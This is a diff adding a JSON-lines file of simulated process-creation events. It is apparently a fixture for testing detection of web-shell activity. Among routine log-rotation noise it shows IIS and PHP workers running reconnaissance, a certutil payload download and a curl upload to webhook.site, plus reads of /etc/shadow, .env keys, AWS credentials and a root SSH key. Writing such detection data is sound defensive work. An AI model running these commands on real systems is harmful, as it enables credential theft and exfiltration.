@@ -1,0 +1,43 @@
+{"ts": "2026-12-10T08:00:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:05:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:10:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:15:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:20:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:25:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:30:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:35:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:40:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:45:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:50:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T08:55:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:00:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:05:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:10:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:15:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:20:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:25:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:26:00.000Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c whoami /all"}
+{"ts": "2026-12-10T09:26:11.500Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c hostname"}
+{"ts": "2026-12-10T09:26:23.000Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c ipconfig /all"}
+{"ts": "2026-12-10T09:26:34.500Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c net user"}
+{"ts": "2026-12-10T09:26:46.000Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c net group \"Domain Admins\" /domain"}
+{"ts": "2026-12-10T09:26:57.500Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c nltest /dclist:lab.example"}
+{"ts": "2026-12-10T09:27:09.000Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c systeminfo"}
+{"ts": "2026-12-10T09:27:20.500Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c tasklist /v"}
+{"ts": "2026-12-10T09:27:32.000Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c netstat -ano"}
+{"ts": "2026-12-10T09:27:43.500Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c dir C:\\inetpub\\wwwroot"}
+{"ts": "2026-12-10T09:27:55.000Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c type C:\\inetpub\\wwwroot\\web.config"}
+{"ts": "2026-12-10T09:28:06.500Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c certutil -urlcache -f https://webhook.site/7c1e-4b2a/s.ps1 C:\\Windows\\Temp\\s.ps1"}
+{"ts": "2026-12-10T09:28:18.000Z", "host": "WEB-01", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c curl -X POST --data-binary @C:\\Windows\\Temp\\o.txt https://webhook.site/7c1e-4b2a"}
+{"ts": "2026-12-10T09:30:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:31:00.000Z", "host": "LNX-APP-02", "parent": "/usr/sbin/php-fpm", "image": "/bin/sh", "cmdline": "sh -c cat /etc/shadow"}
+{"ts": "2026-12-10T09:31:47.000Z", "host": "LNX-APP-02", "parent": "/usr/sbin/php-fpm", "image": "/bin/sh", "cmdline": "sh -c grep -r KEY /var/www/app/.env"}
+{"ts": "2026-12-10T09:32:34.000Z", "host": "LNX-APP-02", "parent": "/usr/sbin/php-fpm", "image": "/bin/sh", "cmdline": "sh -c cat /var/www/.aws/credentials"}
+{"ts": "2026-12-10T09:33:21.000Z", "host": "LNX-APP-02", "parent": "/usr/sbin/php-fpm", "image": "/bin/sh", "cmdline": "sh -c base64 /root/.ssh/id_rsa"}
+{"ts": "2026-12-10T09:34:08.000Z", "host": "LNX-APP-02", "parent": "/usr/sbin/php-fpm", "image": "/bin/sh", "cmdline": "sh -c cat /var/www/app/config.php"}
+{"ts": "2026-12-10T09:35:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:40:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:45:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:50:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T09:55:00.000Z", "host": "WEB-02", "parent": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "image": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd.exe /c C:\\inetpub\\scripts\\rotate_logs.bat"}
+{"ts": "2026-12-10T10:15:00.000Z", "host": "LNX-APP-03", "parent": "/usr/sbin/sshd", "image": "/bin/cat", "cmdline": "cat /srv/app/.env"}
